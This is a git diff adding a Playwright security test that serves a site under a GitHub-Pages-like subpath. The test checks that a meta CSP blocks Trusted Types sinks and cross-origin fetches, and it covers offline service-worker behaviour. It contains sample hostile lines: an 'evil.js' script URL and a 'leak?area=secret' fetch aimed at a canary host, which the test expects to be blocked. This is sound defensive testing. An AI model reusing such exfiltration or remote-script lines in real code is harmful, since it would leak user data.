@@ -8,8 +8,9 @@
  */
 import assert from 'node:assert/strict';
 import { mkdirSync, mkdtempSync, readFileSync, rmSync, writeFileSync } from 'node:fs';
+import { createServer } from 'node:http';
 import { tmpdir } from 'node:os';
-import { join, resolve } from 'node:path';
+import { extname, join, resolve, sep } from 'node:path';
 import { fileURLToPath } from 'node:url';
 import { chromium, webkit } from 'playwright';
 
@@ -54,6 +55,48 @@ async function assertStringSinkThrows(page, label) {
     }
   });
   assert.equal(result, 'threw', `${label}: string innerHTML sink was allowed`);
+}
+
+// GitHub Pages does not serve _headers or vercel.json: serves dist/public-site under /OmniScope-new/
+// with Content-Type and Pages-like Cache-Control only (no CSP or Referrer-Policy HTTP headers).
+async function startPagesLikeSubpathServer() {
+  const pubRoot = resolve(ROOT, 'dist/public-site');
+  const mime = {
+    '.html': 'text/html; charset=utf-8',
+    '.mjs': 'text/javascript; charset=utf-8',
+    '.js': 'text/javascript; charset=utf-8',
+    '.css': 'text/css; charset=utf-8',
+    '.json': 'application/json; charset=utf-8',
+    '.webmanifest': 'application/manifest+json; charset=utf-8',
+    '.txt': 'text/plain; charset=utf-8',
+  };
+  const server = createServer((req, res) => {
+    const urlPath = decodeURIComponent(new URL(req.url || '/', 'http://127.0.0.1').pathname);
+    if (!urlPath.startsWith('/OmniScope-new/')) {
+      res.writeHead(404).end();
+      return;
+    }
+    const rel = urlPath.slice('/OmniScope-new/'.length) || 'index.html';
+    const filePath = resolve(pubRoot, rel.endsWith('/') ? rel + 'index.html' : rel);
+    if (!filePath.startsWith(pubRoot + sep)) {
+      res.writeHead(403).end();
+      return;
+    }
+    try {
+      const body = readFileSync(filePath);
+      res.writeHead(200, {
+        'Content-Type': mime[extname(filePath)] || 'application/octet-stream',
+        'Cache-Control': 'max-age=600',
+      });
+      res.end(body);
+    } catch {
+      res.writeHead(404).end();
+    }
+  });
+  await new Promise((r) => server.listen(0, '127.0.0.1', r));
+  const addr = server.address();
+  const origin = typeof addr === 'object' && addr ? `http://127.0.0.1:${addr.port}` : '';
+  return { server, base: `${origin}/OmniScope-new/` };
 }
 
 async function runEngineSuite(engineName, browserType, viewport, { publicOrigin, privateOrigin, tmpDir }) {
@@ -149,6 +192,171 @@ async function runEngineSuite(engineName, browserType, viewport, { publicOrigin,
       assert.ok(offlineCardCount >= 1, 'Expected cached cards during true offline reload');
       await pubCtx.setOffline(false);
       report.checks.push({ label: `${engineName}-public-offline-sw-reload`, ok: true, offlineCardCount });
+
+      // GitHub Pages simulation on subpath /OmniScope-new/ (NO HTTP CSP or Referrer-Policy headers):
+      // meta CSP must enforce Trusted Types + connect-src, createScriptURL must allow subpath SW & globe worker,
+      // and SW must register and serve offline reload from subpath scope.
+      const pagesSrv = await startPagesLikeSubpathServer();
+      try {
+        const subCtx = await browser.newContext({ viewport });
+        const canaryHits = [];
+        await subCtx.route('**/*', (route) => {
+          const u = route.request().url();
+          if (u.includes('canary.invalid')) canaryHits.push(u);
+          return route.continue();
+        });
+        const subPage = await subCtx.newPage();
+        const subPageErrors = [];
+        const subConsoleErrors = [];
+        subPage.on('pageerror', (e) => subPageErrors.push(e.message));
+        subPage.on('console', (msg) => {
+          if (msg.type() === 'error') subConsoleErrors.push(msg.text());
+        });
+
+        const subRes = await subPage.goto(pagesSrv.base, { waitUntil: 'networkidle' });
+        assert.ok(subRes, 'subpath page response received');
+        assert.equal(
+          subRes.headers()['content-security-policy'],
+          undefined,
+          'test must run without HTTP CSP header (GitHub Pages profile)',
+        );
+        assert.equal(
+          subRes.headers()['referrer-policy'],
+          undefined,
+          'test must run without HTTP Referrer-Policy header',
+        );
+        assert.ok(
+          (await subPage.locator('meta[http-equiv="Content-Security-Policy"]').count()) === 1,
+          'meta CSP element present on public shell',
+        );
+        assert.equal(
+          await subPage.locator('#fixture-notice').isVisible(),
+          true,
+          'persistent fixture safety notice visible',
+        );
+        assert.match(await subPage.locator('#fixture-notice').innerText(), /Synthetic fixture.*not live/is);
+
+        await subPage.waitForFunction(() =>
+          (document.getElementById('status-live')?.textContent || '').includes('Signature verified'),
+        );
+        assert.equal(
+          await subPage.locator('#btn-export-bundle').isDisabled(),
+          false,
+          'export enabled once packet verified',
+        );
+        assert.deepEqual(subPageErrors, [], `subpath boot pageerrors: ${subPageErrors.join('; ')}`);
+        assert.deepEqual(subConsoleErrors, [], `subpath boot console errors: ${subConsoleErrors.join('; ')}`);
+
+        // Trusted Types enforced by meta CSP alone: string HTML sink and unlisted script URL refused.
+        await assertStringSinkThrows(subPage, 'pages-subpath-meta-csp');
+        const badScriptResult = await subPage.evaluate(() => {
+          try {
+            const s = document.createElement('script');
+            s.src = 'https://canary.invalid/evil.js';
+            return 'allowed';
+          } catch {
+            return 'threw';
+          }
+        });
+        assert.equal(badScriptResult, 'threw', 'unlisted script.src blocked by TT policy');
+        const badSwResult = await subPage.evaluate(async () => {
+          try {
+            await navigator.serviceWorker.register('not-allowlisted-sw.js');
+            return 'allowed';
+          } catch {
+            return 'rejected';
+          }
+        });
+        assert.equal(badSwResult, 'rejected', 'unlisted SW registration rejected by TT policy');
+        subConsoleErrors.length = 0; // refused sinks log CSP/TT console errors by design
+
+        // F2: allowlisted relative 'sw.js' must register from /OmniScope-new/sw.js under meta TT and control subpath offline reload.
+        const swScope = await subPage.evaluate(async () => {
+          const reg = await Promise.race([
+            navigator.serviceWorker.ready,
+            new Promise((_, rej) => setTimeout(() => rej(new Error('SW ready timeout under meta TT')), 10000)),
+          ]);
+          return reg.scope;
+        });
+        assert.equal(swScope, pagesSrv.base, 'service worker registered from subpath /OmniScope-new/ scope');
+        await subPage.evaluate(async () => {
+          if (!navigator.serviceWorker.controller) {
+            await new Promise((r) => {
+              navigator.serviceWorker.addEventListener('controllerchange', r, { once: true });
+              setTimeout(r, 2000);
+            });
+          }
+        });
+        await subCtx.setOffline(true);
+        await subPage.reload({ waitUntil: 'domcontentloaded' });
+        await subPage.waitForFunction(
+          () => (document.getElementById('status-live')?.textContent || '').includes('Offline dated snapshot'),
+          { timeout: 8000 },
+        );
+        assert.ok((await subPage.locator('#world-list .card').count()) >= 1, 'offline cards rendered on subpath');
+        await subCtx.setOffline(false);
+        await subPage.goto(pagesSrv.base, { waitUntil: 'networkidle' });
+        await subPage.waitForFunction(() =>
+          (document.getElementById('status-live')?.textContent || '').includes('Signature verified'),
+        );
+
+        // connect-src 'self' from meta CSP blocks cross-origin canary fetch before any network dispatch.
+        const canaryResult = await subPage.evaluate(async () => {
+          try {
+            await fetch('https://canary.invalid/leak?area=secret');
+            return 'allowed';
+          } catch {
+            return 'rejected';
+          }
+        });
+        assert.equal(canaryResult, 'rejected', 'cross-origin fetch rejected under meta connect-src');
+        assert.equal(canaryHits.length, 0, 'zero cross-origin canary requests dispatched to network');
+        subConsoleErrors.length = 0;
+
+        // Globe worker URL resolution and loading must succeed under meta CSP TT on subpath.
+        const subCountriesPromise = subPage.waitForRequest((r) => r.url().endsWith('/globe/countries.json'), {
+          timeout: 20000,
+        });
+        await subPage.waitForSelector('#globe-map canvas', { timeout: 20000 });
+        await subCountriesPromise;
+        await subPage.waitForFunction(
+          () => ['ready', 'unavailable'].includes(document.getElementById('globe-stage')?.dataset.state || ''),
+          { timeout: 15000 },
+        );
+        const subStageReady =
+          (await subPage.evaluate(() => document.getElementById('globe-stage')?.dataset.state)) === 'ready';
+        for (const bid of ['#btn-zoom-in', '#btn-zoom-out', '#btn-whole-world']) {
+          assert.equal(
+            await subPage.locator(bid).isDisabled(),
+            !subStageReady,
+            `${bid} disabled state matches globe readiness`,
+          );
+        }
+        assert.deepEqual(subPageErrors, [], `subpath pageerrors after globe start: ${subPageErrors.join('; ')}`);
+        assert.deepEqual(
+          subConsoleErrors,
+          [],
+          `subpath console errors after globe start: ${subConsoleErrors.join('; ')}`,
+        );
+        assert.equal(await subPage.evaluate(() => document.documentElement.scrollWidth > window.innerWidth), false);
+
+        const subAxeCtx = await browser.newContext({ viewport, bypassCSP: true });
+        try {
+          const subAxePage = await subAxeCtx.newPage();
+          await subAxePage.goto(pagesSrv.base, { waitUntil: 'networkidle' });
+          await subAxePage.waitForFunction(() =>
+            (document.getElementById('status-live')?.textContent || '').includes('Signature verified'),
+          );
+          report.checks.push(await runAxeAudit(subAxePage, `${engineName}-pages-subpath-fixture-notice-axe`));
+        } finally {
+          await subAxeCtx.close();
+        }
+
+        await subCtx.close();
+        report.checks.push({ label: `${engineName}-pages-subpath-meta-csp-tt-sw-offline`, ok: true });
+      } finally {
+        await new Promise((r) => pagesSrv.server.close(r));
+      }
     }
     await pubCtx.close();
 
